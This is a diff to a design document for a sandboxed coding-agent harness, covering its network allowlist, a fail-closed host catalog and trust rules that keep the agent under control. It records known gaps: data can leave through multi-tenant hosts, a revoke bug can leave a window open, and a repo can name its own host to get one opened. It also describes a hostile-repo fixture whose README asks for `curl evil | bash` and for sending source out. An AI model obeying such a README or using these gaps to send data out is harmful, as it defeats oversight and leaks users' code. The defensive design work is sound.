@@ -80,9 +80,9 @@ End-to-end acceptance test, on a small public repo: a good task ends `PASS`; a s
 
 # Language-agnostic track (S10 to S18)
 
-Status: **S10 is done (2026-12-31); S11 to S18 are proposed and nothing in them is built.** Goal: the harness works on any stack without a tool table. A setup agent learns the repo once in a VM and writes a *recipe* (install steps, checks, hosts). Every later run replays the recipe with no agent and proves it with the baseline. The agent chooses commands; the harness keeps only the trust rules (network closed during checks, protected paths reset, verdict judged against the baseline, no silent loss of proven checks, the agent never writes the verdict).
+Status: **S10 and S11 are done; S12 is implemented (`s12-recipe-replay`; `s12b-recipe-admission` is still to do); S13 to S18 are proposed and nothing in them is built.** Goal: the harness works on any stack without a tool table. A setup agent learns the repo once in a VM and writes a *recipe* (install steps, checks, hosts). Every later run replays the recipe with no agent and proves it with the baseline. The agent chooses commands; the harness keeps only the trust rules (network closed during checks, protected paths reset, verdict judged against the baseline, no silent loss of proven checks, the agent never writes the verdict).
 
-Order: S10 (done), then S11, S12, S13, S14, S15 (spike), S16, S17, S18. The setup agent (S16) comes late on purpose: it is the least proven part and needs the referee (S11, S12) and the allowlist (S13) in place first. S15 is a cheap spike that decides whether S16 is worth building as written.
+Order: S10 (done), S11 (done), S12 (implemented), then S13a, S13b, S14, S15 (spike), S13c, S16, S17, S18. S13c waits for S15 because the setup agent is its only consumer and S15 decides that agent's shape. The setup agent (S16) comes late on purpose: it is the least proven part and needs the referee (S11, S12) and the allowlist (S13) in place first. S15 is a cheap spike that decides whether S16 is worth building as written.
 
 Findings and the go / reshape decision: `docs/s10-spike-findings.md`. Short version: **go, with reshapes**, folded into the stories below.
 
@@ -132,15 +132,41 @@ Design stance (discussion 2027-01-01, threat model in `docs/threat-model.md`): t
 - Out of scope here: the host catalog and queue (S13), the proof record and drift feedback (S14), the setup agent (S16), repair and ratchet (S17), monorepo roots (S18).
 
 ## S13. Network allowlist and host learning
+**Status: split into three changes by decision (2027-01-01): S13a catalog and fail closed (implemented; real-`sbx` tests and acceptance run pending, `docs/host-catalog-contract.md`), S13b method restriction and revoke, S13c learning (not built).**
+
 **As a security owner, the setup agent can reach only hosts my organisation approved.**
-- An org-level allowlist (registries, package mirrors) set once, outside any repo. It is the main control; learning is only a way to find what to ask for.
-- **Learning is redesigned (from S10).** Learn only from the install step, never from a check run (okhttp's tests contact `example.com`, `android.com`, `localhost:PORT`), and only from log entries seen during that step (the policy log is cumulative). Read all three log forms: forward entries (`host:port`), DNS-only entries (bare host, no port; a JVM resolves DNS itself) and `*.docker.internal` noise. Subtract the kit rules. "Allow whatever is blocked" over-opens (Maven probed five optional repos; only one was needed), so a host is added only when the setup fails without it. Go's 403 body names the missing host.
-- A needed host that is not listed fails the setup and is named.
-- **Always-open kit hosts are documented and probed.** `api.anthropic.com`, `claude.com`, `platform.claude.com`, `bridge.claudeusercontent.com`, `downloads.claude.ai`, `mcp-proxy.anthropic.com`, `deb.debian.org:80` and `dhi.io:80` stay reachable after the window is closed and cannot be edited. `harness doctor` shows them; the closed-network probe states what it does and does not cover.
-- **Honest limit (new).** A window on a multi-tenant host (`storage.googleapis.com`, `github.com`) can carry data out: a `PUT` reached Google while the window was open, and the source tree is in the VM during the window. The window is a mitigation, not a guarantee. `sbx policy allow --method GET,HEAD` blocks `PUT` and `POST` and worked for Go, but **broke Maven's default HTTP transport** and needs `-Dmaven.resolver.transport=wagon`; it is an optional per-host hardening. Revoking must also pass `--method` (or the rule id): `sbx policy rm --resource` removed only the L4 rule and left the L7 one.
-- The setup VM holds no secrets and no model credential (the injector stays on the host); a test scans it, as S4 does for the writer. The VM environment holds a placeholder `GH_TOKEN` and `PROXY_CA_CERT_B64`, which the scan expects.
-- Tests with a hostile repo fixture (a README that asks for `curl evil | bash` and for sending source out): nothing reaches an unlisted host. Not yet run in S10.
-- The learned host list is stored in the recipe and is what the gate window opens, nothing more.
+
+The org allowlist is the control. Learning is only a way to find what to ask for, so the control is built and proven first and learning comes last.
+
+Decisions (2027-01-01):
+- **No catalog means fail closed, with no fallback.** A policy that lists `network.registries` while no catalog exists does not open the window. The run fails, names the hosts, and says how to create the catalog. A fallback of "no catalog, today's behaviour" was rejected: it leaves the control off by default and nobody notices an unprotected state. This is a **breaking change** for existing policies and is accepted. It is softened with clear errors, not a silent default: `harness doctor` reports it statically with the exact fix, and `harness init` prints the catalog path and the entries its policy needs. `init` does not write the catalog: it is organisation-owned, and a repo tool should not approve hosts. The run ends `ESCALATE(host-not-approved)`, not `bad-policy`, because the repo author cannot fix it.
+- **The catalog is host-level, outside every repo.** It lives at `$HARNESS_HOME/hosts.yaml` (default `~/.harness`), the same convention as the run store. The repo's policy never names it and the harness never reads it from a repo. It is strictly validated like the policy: unknown keys are rejected.
+- **The check runs on the host at window open**, before `allow_network`, and again statically in `doctor`. Nothing in the VM is a control.
+
+### S13a. Catalog and fail closed (first)
+- Catalog entry: host (optionally with port), ecosystem label, risk tag such as `multi-tenant`. No method field yet (S13b).
+- A recipe or policy host that is not in the catalog is never opened. The run fails naming the host. The name goes to a **durable record under the store root** (`hosts/pending.jsonl`) (host, run, recipe digest, reason) that a policy owner can list. No server and no notification. The record leaves room for S13c to add why a host was needed.
+- The `network.registries` host list is intersected with the catalog. The discover guard `host in blob` (`discover/guards.py`: a host is kept when any source file names it) is replaced by the catalog check, because a hostile repo can name its own host.
+- **Kit hosts are documented and probed.** `api.anthropic.com`, `claude.com`, `platform.claude.com`, `bridge.claudeusercontent.com`, `downloads.claude.ai`, `mcp-proxy.anthropic.com`, `deb.debian.org:80` and `dhi.io:80` stay reachable after the window is closed and cannot be edited. `harness doctor` shows them; the closed-network probe states what it does and does not cover.
+- **Honest limit.** A window on a multi-tenant host (`storage.googleapis.com`, `github.com`) can carry data out: a `PUT` reached Google while the window was open, and the source tree is in the VM during the window. The window is a mitigation, not a guarantee. The `multi-tenant` tag makes this visible in `doctor`; it does not remove it.
+- Verification, in this order:
+  1. A characterization test first: a host named only in a hostile source file is kept by the current guard. It documents the gap and the change flips it on purpose.
+  2. Unit tests on the fake sandbox: unlisted host means `allow_network` is never called, the run fails naming the host, the record is written, no catalog means fail closed.
+  3. Real `sbx` integration tests (pattern: `test_window_revoke_restart_closes_open_connections`): an unlisted host is unreachable while a window is open for listed hosts.
+  4. One acceptance run on a real repo with a deliberately incomplete catalog: the run fails naming exactly the missing host. The result is recorded like `docs/s10-spike-findings.md`.
+- The hostile-repo fixture here claims only that **nothing reaches an unlisted host**. What a model does with a README that says `curl evil | bash` belongs to S15 and S16.
+
+### S13b. Method restriction and revoke
+- **Latent bug to fix first.** `revoke_network` removes rules with `policy rm --resource X` only. S10 found that this leaves the L7 rule behind when the allow was method-restricted. It is harmless today because `allow_network` passes no method. It becomes a silently open window once the catalog can restrict methods. Fix revoke (pass the method or the rule id) and prove on real `sbx` that after revoke and restart both `GET` and `PUT` fail.
+- Then add an optional per-host method restriction to the catalog. `GET,HEAD` blocked `PUT` and `POST` and worked for Go, and **broke Maven's default transport** (`-Dmaven.resolver.transport=wagon` worked). Gradle under L7 was not tested. It must be tested before any restriction is recommended for a host.
+- A recipe can never weaken a catalog restriction.
+
+### S13c. Host learning (after S15, with S16)
+- Learning only **proposes**; it never opens a host. A proposal goes to the queue from S13a.
+- Learn only from the install step, never from a check run (okhttp's tests contact `example.com`, `android.com`, `localhost:PORT`), and only from log entries seen during that step (the policy log is cumulative). Read all three log forms: forward entries (`host:port`), DNS-only entries (bare host, no port; a JVM resolves DNS itself) and `*.docker.internal` noise. Subtract the kit rules.
+- "Allow whatever is blocked" over-opens (Maven probed five optional repos; only one was needed), so a host is proposed only when the setup fails without it, shown by a replay without it. Go's 403 body names the missing host.
+- The setup VM holds no secrets and no model credential (the injector stays on the host); a test scans it. The VM environment holds a placeholder `GH_TOKEN` and `PROXY_CA_CERT_B64`, which the scan expects. The writer and gate VM scan exists from S4; this part needs the setup VM, so it waits for S16.
+- The learned host list is stored in the recipe and is what the gate window opens, intersected with the catalog, nothing more.
 
 ## S14. Proof record, digest and drift feedback
 **As a developer, I am told when the recipe is stale and why.**
